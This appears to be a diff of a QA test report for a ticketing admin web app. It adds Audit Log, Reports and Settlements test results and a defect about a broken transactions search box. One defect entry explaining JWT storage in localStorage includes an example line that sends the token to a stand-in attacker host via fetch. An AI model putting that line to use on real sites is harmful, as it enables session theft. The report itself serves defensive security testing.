@@ -753,76 +753,6 @@
     "defectId": null
   },
   {
-    "id": "TC-SA-RPT-001",
-    "module": "Reports",
-    "title": "loads on the Transactions tab by default",
-    "testData": "Navigate to /sa/reports as Super Admin",
-    "expected": "\"Transactions\" tab is selected by default; its heading and search box are visible.",
-    "actual": "Matches expected result.",
-    "status": "Pass",
-    "priority": "Medium",
-    "severity": "Minor",
-    "durationMs": 2050,
-    "screenshot": "TC-SA-RPT-001.png",
-    "defectId": null
-  },
-  {
-    "id": "TC-SA-RPT-002",
-    "module": "Reports",
-    "title": "switches to Counter Reports",
-    "testData": "Click \"Counter Reports\" tab",
-    "expected": "Tab becomes selected; \"Counter Reports\" heading is shown.",
-    "actual": "Matches expected result.",
-    "status": "Pass",
-    "priority": "Medium",
-    "severity": "Minor",
-    "durationMs": 1989,
-    "screenshot": "TC-SA-RPT-002.png",
-    "defectId": null
-  },
-  {
-    "id": "TC-SA-RPT-003",
-    "module": "Reports",
-    "title": "switches to GST Reports",
-    "testData": "Click \"GST Reports\" tab",
-    "expected": "Tab becomes selected; \"GST Reports\" heading is shown.",
-    "actual": "Matches expected result.",
-    "status": "Pass",
-    "priority": "Medium",
-    "severity": "Minor",
-    "durationMs": 1893,
-    "screenshot": "TC-SA-RPT-003.png",
-    "defectId": null
-  },
-  {
-    "id": "TC-SA-RPT-004",
-    "module": "Reports",
-    "title": "switches to Shift Reports",
-    "testData": "Click \"Shift Reports\" tab",
-    "expected": "Tab becomes selected; \"Shift Reports\" heading is shown.",
-    "actual": "Matches expected result.",
-    "status": "Pass",
-    "priority": "Medium",
-    "severity": "Minor",
-    "durationMs": 2135,
-    "screenshot": "TC-SA-RPT-004.png",
-    "defectId": null
-  },
-  {
-    "id": "TC-SA-RPT-005",
-    "module": "Reports",
-    "title": "exposes the shared date range and event filters on every tab",
-    "testData": "Switch across Counter/GST/Shift Reports tabs",
-    "expected": "Date range, Event filter, Reset and Apply Filters controls are visible on every tab.",
-    "actual": "Matches expected result.",
-    "status": "Pass",
-    "priority": "Low",
-    "severity": "Minor",
-    "durationMs": 2140,
-    "screenshot": "TC-SA-RPT-005.png",
-    "defectId": null
-  },
-  {
     "id": "TC-SA-PUBBOOK-001",
     "module": "Public Booking",
     "title": "DEF-013: a Completed event has no delete action anywhere in the admin UI",
@@ -3719,6 +3649,216 @@
     "durationMs": 17468,
     "screenshot": "TC-SA-CTR-001.png",
     "defectId": null
+  },
+  {
+    "id": "TC-SA-AUDIT-001",
+    "module": "Audit Log",
+    "title": "loads with its filters, export actions, and a populated table",
+    "testData": "Navigate to /sa/audit-log as Super Admin",
+    "expected": "Date range, Action and User filters, search box, export action, and a non-empty table of audit entries are all visible.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Medium",
+    "severity": "Minor",
+    "durationMs": 3187,
+    "screenshot": "TC-SA-AUDIT-001.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-AUDIT-002",
+    "module": "Audit Log",
+    "title": "the \"Login\" filter chip narrows both the table and the Action dropdown",
+    "testData": "Select \"Login\" from the Action filter",
+    "expected": "Table narrows to only Login entries; Action dropdown reflects \"Login\" as selected.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Medium",
+    "severity": "Minor",
+    "durationMs": 3259,
+    "screenshot": "TC-SA-AUDIT-002.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-AUDIT-003",
+    "module": "Audit Log",
+    "title": "searching narrows the table to matching entries",
+    "testData": "Type a matching term into the Audit Log search box",
+    "expected": "A server-side request fires (confirmed via page.waitForResponse against an /audit GET) and the table narrows to matching entries only.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Medium",
+    "severity": "Minor",
+    "durationMs": 3001,
+    "screenshot": "TC-SA-AUDIT-003.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-AUDIT-004",
+    "module": "Audit Log",
+    "title": "opening an entry shows its full detail and the immutability notice",
+    "testData": "Click a row in the Audit Log table",
+    "expected": "A detail dialog opens showing the full entry and a notice that the audit trail is immutable.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Medium",
+    "severity": "Minor",
+    "durationMs": 3139,
+    "screenshot": "TC-SA-AUDIT-004.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-RPT-001",
+    "module": "Reports",
+    "title": "loads on the Transactions tab by default",
+    "testData": "Navigate to /sa/reports as Super Admin",
+    "expected": "\"Transactions\" tab is selected by default; its heading and search box are visible.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Medium",
+    "severity": "Minor",
+    "durationMs": 2310,
+    "screenshot": "TC-SA-RPT-001.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-RPT-002",
+    "module": "Reports",
+    "title": "switches to Counter Reports",
+    "testData": "Click \"Counter Reports\" tab",
+    "expected": "Tab becomes selected; \"Counter Reports\" heading is shown.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Medium",
+    "severity": "Minor",
+    "durationMs": 2952,
+    "screenshot": "TC-SA-RPT-002.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-RPT-003",
+    "module": "Reports",
+    "title": "switches to Employee Reports",
+    "testData": "Click \"Employee Reports\" tab",
+    "expected": "Tab becomes selected; \"Employee Reports\" heading is shown.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Medium",
+    "severity": "Minor",
+    "durationMs": 2968,
+    "screenshot": "TC-SA-RPT-003.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-RPT-004",
+    "module": "Reports",
+    "title": "switches to GST Reports",
+    "testData": "Click \"GST Reports\" tab",
+    "expected": "Tab becomes selected; \"GST Reports\" heading is shown.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Medium",
+    "severity": "Minor",
+    "durationMs": 2790,
+    "screenshot": "TC-SA-RPT-004.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-RPT-005",
+    "module": "Reports",
+    "title": "switches to Shift Reports",
+    "testData": "Click \"Shift Reports\" tab",
+    "expected": "Tab becomes selected; \"Shift Reports\" heading is shown.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Medium",
+    "severity": "Minor",
+    "durationMs": 3350,
+    "screenshot": "TC-SA-RPT-005.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-RPT-006",
+    "module": "Reports",
+    "title": "exposes the shared date range and event filters on every tab",
+    "testData": "Switch across Counter/Employee/GST/Shift Reports tabs",
+    "expected": "Date range, Event filter, Reset and Apply Filters controls are visible on every tab.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Low",
+    "severity": "Minor",
+    "durationMs": 2838,
+    "screenshot": "TC-SA-RPT-006.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-RPT-007",
+    "module": "Reports",
+    "title": "Transactions-only filters (Sales, Gateway, Status) are visible",
+    "testData": "Load Transactions tab (default) as Super Admin",
+    "expected": "Sales, Gateway and Status filter dropdowns are visible — specific to this tab, not shared with Counter/Employee/GST/Shift Reports.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Low",
+    "severity": "Minor",
+    "durationMs": 2708,
+    "screenshot": "TC-SA-RPT-007.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-RPT-008",
+    "module": "Reports",
+    "title": "DEF-019: search box does not narrow Transactions to a real, matching ticket number",
+    "testData": "Publish a 1-category event, sell 1 Adult ticket via the Web Counter, then type that exact ticket number into Reports > Transactions search box",
+    "expected": "Table narrows to the 1 row matching the ticket number.",
+    "actual": "FAILS — confirmed live: typing a real, currently-visible ticket number (or any correct substring of it) never narrows the table; it keeps showing every transaction for the day. Only a deliberately non-matching nonsense string correctly returns 0 rows. See DEF-019.",
+    "status": "Fail",
+    "priority": "High",
+    "severity": "Major",
+    "durationMs": 24831,
+    "screenshot": "TC-SA-RPT-008.png",
+    "defectId": "DEF-019"
+  },
+  {
+    "id": "TC-SA-RPT-009",
+    "module": "Reports",
+    "title": "Event filter narrows Transactions to exactly one freshly-created sale, and Reset clears it",
+    "testData": "Publish a 1-category event, sell 1 Adult ticket via the Web Counter, select that event in the Event filter + Apply Filters, then click Reset",
+    "expected": "Table and \"Total Tickets Sold\" tile narrow to exactly this 1 sale after Apply Filters; Reset reverts the Event filter to \"All Events\" and clears the search box.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "High",
+    "severity": "Minor",
+    "durationMs": 15625,
+    "screenshot": "TC-SA-RPT-009.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-SET-001",
+    "module": "Settlements",
+    "title": "loads on Settlement reports with the fetch action and existing reports visible",
+    "testData": "Navigate to /sa/settlements as Super Admin",
+    "expected": "\"Settlement reports\" tab is selected by default; \"Fetch from bank\" button, Settlement date/Bank-Gateway/Has rows filters, and the reports table are all visible.",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Medium",
+    "severity": "Minor",
+    "durationMs": 2495,
+    "screenshot": "TC-SA-SET-001.png",
+    "defectId": null
+  },
+  {
+    "id": "TC-SA-SET-002",
+    "module": "Settlements",
+    "title": "switches to Unsettled payments with its filters and exports",
+    "testData": "Click \"Unsettled payments\" tab",
+    "expected": "Tab becomes selected; Sale date/Status/Source/Gateway filters, search box, Overdue-only toggle, and Excel/CSV export buttons are all visible; Status defaults to \"Pending\".",
+    "actual": "Matches expected result.",
+    "status": "Pass",
+    "priority": "Medium",
+    "severity": "Minor",
+    "durationMs": 2626,
+    "screenshot": "TC-SA-SET-002.png",
+    "defectId": null
   }
 ]</script>
 <script id="defects-data" type="application/json">[
@@ -4040,11 +4180,29 @@
     "actual": "The JWT access token is stored in plain localStorage under the key 'ttdc_token' (confirmed live for both Super Admin and Sub Admin sessions), fully readable by any JavaScript executing on the page — including injected/third-party script, if any XSS vector ever exists elsewhere in the app.",
     "impact": "This isn't exploitable on its own — it requires a separate XSS bug to matter — but it removes a standard defense-in-depth layer: with an httpOnly cookie, even a successful XSS injection couldn't steal the session; with localStorage, it trivially can (`fetch(attacker.com, {body: localStorage.getItem('ttdc_token')})`). Also means any browser extension with page-script access, or a supply-chain-compromised third-party script tag, can read every logged-in user's token. Recommend migrating to httpOnly, Secure, SameSite cookies for session storage. The token's other properties are solid: confirmed live that logout genuinely invalidates it server-side (not just client-side), a tampered signature or payload is rejected outright (401), and it carries a bounded 8-hour expiry — see tests/rbac/session-token-handling.spec.ts.",
     "devNote": "Retested 2026-12-15 as part of the full security suite (tests/rbac/session-token-handling.spec.ts, all 6 tests passing) — still reproduces, no architecture change here. Left Open; this is a recommendation for a future hardening pass, not a quick fix."
+  },
+  {
+    "id": "DEF-019",
+    "title": "Reports > Transactions search box never narrows rows for real matching text — only an empty result works",
+    "module": "Reports (Transactions)",
+    "linkedTests": ["tests/super-admin/reports.spec.ts"],
+    "severity": "Major",
+    "priority": "High",
+    "status": "Open",
+    "steps": [
+      "Go to /sa/reports (Transactions tab, default Date range = today) with at least 2 transactions present for today",
+      "Note a real ticket number, visitor-name fragment, or other value visible in the table",
+      "Type that exact value (or any correct substring of it, e.g. just the ticket's numeric suffix) into the Search box"
+    ],
+    "expected": "The table should narrow to only the row(s) matching the search text — confirmed this IS how the box is meant to work, since typing a deliberately non-matching nonsense string (e.g. \"zzz-no-such-ticket-zzz\") correctly returns 0 rows and a \"No transactions\" message.",
+    "actual": "For every REAL, currently-visible value tried (a full ticket number, 4 different correct substrings of it, e.g. the day-suffix, the counter code, the date segment), the table keeps showing the complete unfiltered row set (confirmed live: 4 rows before and after typing, same 4 rows for 5 different valid search terms in a row) — it only ever narrows to 0 rows for non-matching text, never to the actual matching subset for matching text. Re-verified with real per-character typing (not just .fill()) and a 1-1.5s settle wait each time, ruling out a debounce/timing issue.",
+    "impact": "The search box is effectively non-functional for its core purpose (locating a specific transaction by ticket/visitor/bank ref) — a user searching for a real, present transaction sees the entire day's list instead of the one row they're looking for, with no indication anything went wrong. Only searching for something that doesn't exist behaves correctly (by accident, since \"0 matches\" and \"show nothing\" look the same from a broken client-side filter and a correct one).",
+    "devNote": "Found live 2026-12-16 while building functional coverage for Reports search/filters (tests/super-admin/reports.spec.ts). The adjacent Event filter (a separate combobox + Apply Filters, server-side) narrows correctly — this is isolated to the free-text Search input specifically."
   }
 ]
 </script>
 
-<script id="history-data" type="application/json">[{"timestamp":"2026-12-11T00:05:14+05:30","commit":"d6898eb","label":"Add a separate QA report for the dev environment","total":103,"pass":100,"fail":2,"blocked":1,"defects":11},{"timestamp":"2026-12-11T00:44:28+05:30","commit":"7f7f165","label":"Add full Sub Admin module coverage, fold into dev report","total":142,"pass":139,"fail":2,"blocked":1,"defects":12},{"timestamp":"2026-12-11T01:17:44+05:30","commit":"923ccfa","label":"Expand Sub Admin Events/Employees to full test-count parity","total":181,"pass":178,"fail":2,"blocked":1,"defects":12},{"timestamp":"2026-12-11T09:10:09+05:30","commit":"c896f47","label":"Add public customer booking site coverage; find 3 new event-lifecycle defects","total":189,"pass":186,"fail":2,"blocked":1,"defects":15},{"timestamp":"2026-12-11T10:28:43+05:30","commit":"759fbb3","label":"Regenerate dev QA report from a fresh full-suite run","total":189,"pass":186,"fail":2,"blocked":1,"defects":15},{"timestamp":"2026-12-11T12:56:02+05:30","commit":"5fd17a7","label":"Log GST split-calculation bugs on the Counter POS device and public booking UI","total":189,"pass":186,"fail":2,"blocked":1,"defects":17},{"timestamp":"2026-12-11T17:17:40+05:30","commit":"16651a6","label":"Make defect Status and Dev Note editable in-browser, with export buttons","total":189,"pass":186,"fail":2,"blocked":1,"defects":17},{"timestamp":"2026-12-11T18:28:25+05:30","commit":"57d6c56","label":"Add a Today vs Yesterday comparison card to the Summary sheet","total":189,"pass":186,"fail":2,"blocked":1,"defects":17},{"timestamp":"2026-12-14T13:23:51+05:30","commit":"2162bc9","label":"Add UI-level RBAC test suite (tests/rbac/)","total":189,"pass":186,"fail":2,"blocked":1,"defects":18},{"timestamp":"2026-12-14T15:30:23+05:30","commit":"29e4f64","label":"Add session & token handling tests; log JWT-in-localStorage as DEF-018","total":189,"pass":186,"fail":2,"blocked":1,"defects":19},{"timestamp":"2026-12-14T16:57:34+05:30","commit":"c0353b9","label":"Fix a leftover stale comment in stored-xss.spec.ts","total":189,"pass":186,"fail":2,"blocked":1,"defects":18},{"timestamp":"2026-12-14T17:02:06+05:30","commit":"ee063b2","label":"Add Audit Log and Super Admin Settlements coverage; fix tests for TEST_ENV=dev","total":189,"pass":186,"fail":2,"blocked":1,"defects":18},{"timestamp":"2026-12-14T18:59:47+05:30","commit":"2c4bab2","label":"Refresh dev QA report to today's date (14 Dec 2026)","total":214,"pass":211,"fail":2,"blocked":1,"defects":18},{"timestamp":"2026-12-15T14:03:46+05:30","commit":"f3bc276","label":"Add the security test suite to the dev report; fix the Create Event wizard","total":214,"pass":173,"fail":39,"blocked":2,"defects":18},{"timestamp":"2026-12-15T17:25:46+05:30","commit":"554d90b","label":"Link the standalone Security Dossier from the main dev report, refresh security evidence","total":214,"pass":173,"fail":39,"blocked":2,"defects":18},{"timestamp":"2026-12-15T17:37:49+05:30","commit":"554d90b","label":"Link the standalone Security Dossier from the main dev report, refresh security evidence","total":214,"pass":174,"fail":38,"blocked":2,"defects":18},{"timestamp":"2026-12-15T17:41:05+05:30","commit":"554d90b","label":"Link the standalone Security Dossier from the main dev report, refresh security evidence","total":214,"pass":180,"fail":32,"blocked":2,"defects":18},{"timestamp":"2026-12-15T18:03:30+05:30","commit":"554d90b","label":"Link the standalone Security Dossier from the main dev report, refresh security evidence","total":214,"pass":205,"fail":7,"blocked":2,"defects":18},{"timestamp":"2026-12-15T18:47:24+05:30","commit":"554d90b","label":"Link the standalone Security Dossier from the main dev report, refresh security evidence","total":214,"pass":189,"fail":23,"blocked":2,"defects":18},{"timestamp":"2026-12-15T20:45:24+05:30","commit":"554d90b","label":"Link the standalone Security Dossier from the main dev report, refresh security evidence","total":214,"pass":205,"fail":9,"blocked":0,"defects":18},{"timestamp":"2026-12-15T23:41:24+05:30","commit":"b0daba2","label":"Fix a race condition in the Create Event wizard and clean up stale test data","total":215,"pass":206,"fail":9,"blocked":0,"defects":18}]</script>
+<script id="history-data" type="application/json">[{"timestamp":"2026-12-11T00:05:14+05:30","commit":"d6898eb","label":"Add a separate QA report for the dev environment","total":103,"pass":100,"fail":2,"blocked":1,"defects":11},{"timestamp":"2026-12-11T00:44:28+05:30","commit":"7f7f165","label":"Add full Sub Admin module coverage, fold into dev report","total":142,"pass":139,"fail":2,"blocked":1,"defects":12},{"timestamp":"2026-12-11T01:17:44+05:30","commit":"923ccfa","label":"Expand Sub Admin Events/Employees to full test-count parity","total":181,"pass":178,"fail":2,"blocked":1,"defects":12},{"timestamp":"2026-12-11T09:10:09+05:30","commit":"c896f47","label":"Add public customer booking site coverage; find 3 new event-lifecycle defects","total":189,"pass":186,"fail":2,"blocked":1,"defects":15},{"timestamp":"2026-12-11T10:28:43+05:30","commit":"759fbb3","label":"Regenerate dev QA report from a fresh full-suite run","total":189,"pass":186,"fail":2,"blocked":1,"defects":15},{"timestamp":"2026-12-11T12:56:02+05:30","commit":"5fd17a7","label":"Log GST split-calculation bugs on the Counter POS device and public booking UI","total":189,"pass":186,"fail":2,"blocked":1,"defects":17},{"timestamp":"2026-12-11T17:17:40+05:30","commit":"16651a6","label":"Make defect Status and Dev Note editable in-browser, with export buttons","total":189,"pass":186,"fail":2,"blocked":1,"defects":17},{"timestamp":"2026-12-11T18:28:25+05:30","commit":"57d6c56","label":"Add a Today vs Yesterday comparison card to the Summary sheet","total":189,"pass":186,"fail":2,"blocked":1,"defects":17},{"timestamp":"2026-12-14T13:23:51+05:30","commit":"2162bc9","label":"Add UI-level RBAC test suite (tests/rbac/)","total":189,"pass":186,"fail":2,"blocked":1,"defects":18},{"timestamp":"2026-12-14T15:30:23+05:30","commit":"29e4f64","label":"Add session & token handling tests; log JWT-in-localStorage as DEF-018","total":189,"pass":186,"fail":2,"blocked":1,"defects":19},{"timestamp":"2026-12-14T16:57:34+05:30","commit":"c0353b9","label":"Fix a leftover stale comment in stored-xss.spec.ts","total":189,"pass":186,"fail":2,"blocked":1,"defects":18},{"timestamp":"2026-12-14T17:02:06+05:30","commit":"ee063b2","label":"Add Audit Log and Super Admin Settlements coverage; fix tests for TEST_ENV=dev","total":189,"pass":186,"fail":2,"blocked":1,"defects":18},{"timestamp":"2026-12-14T18:59:47+05:30","commit":"2c4bab2","label":"Refresh dev QA report to today's date (14 Dec 2026)","total":214,"pass":211,"fail":2,"blocked":1,"defects":18},{"timestamp":"2026-12-15T14:03:46+05:30","commit":"f3bc276","label":"Add the security test suite to the dev report; fix the Create Event wizard","total":214,"pass":173,"fail":39,"blocked":2,"defects":18},{"timestamp":"2026-12-15T17:25:46+05:30","commit":"554d90b","label":"Link the standalone Security Dossier from the main dev report, refresh security evidence","total":214,"pass":173,"fail":39,"blocked":2,"defects":18},{"timestamp":"2026-12-15T17:37:49+05:30","commit":"554d90b","label":"Link the standalone Security Dossier from the main dev report, refresh security evidence","total":214,"pass":174,"fail":38,"blocked":2,"defects":18},{"timestamp":"2026-12-15T17:41:05+05:30","commit":"554d90b","label":"Link the standalone Security Dossier from the main dev report, refresh security evidence","total":214,"pass":180,"fail":32,"blocked":2,"defects":18},{"timestamp":"2026-12-15T18:03:30+05:30","commit":"554d90b","label":"Link the standalone Security Dossier from the main dev report, refresh security evidence","total":214,"pass":205,"fail":7,"blocked":2,"defects":18},{"timestamp":"2026-12-15T18:47:24+05:30","commit":"554d90b","label":"Link the standalone Security Dossier from the main dev report, refresh security evidence","total":214,"pass":189,"fail":23,"blocked":2,"defects":18},{"timestamp":"2026-12-15T20:45:24+05:30","commit":"554d90b","label":"Link the standalone Security Dossier from the main dev report, refresh security evidence","total":214,"pass":205,"fail":9,"blocked":0,"defects":18},{"timestamp":"2026-12-15T23:41:24+05:30","commit":"b0daba2","label":"Fix a race condition in the Create Event wizard and clean up stale test data","total":215,"pass":206,"fail":9,"blocked":0,"defects":18},{"timestamp":"2026-12-16T00:34:51+05:30","commit":"c48cb76","label":"Add Counter (Web) ticket-issuance coverage, closing a long-standing gap","total":225,"pass":215,"fail":10,"blocked":0,"defects":19}]</script>
 
 <script>
 (function () {
@@ -4052,7 +4210,7 @@
   const DEFECTS = JSON.parse(document.getElementById('defects-data').textContent);
   const HISTORY = JSON.parse(document.getElementById('history-data').textContent);
 
-  document.getElementById('exec-date').textContent = '15 Dec 2026';
+  document.getElementById('exec-date').textContent = '16 Dec 2026';
 
   // ---------- sheet switching ----------
   function showSheet(name, opts) {
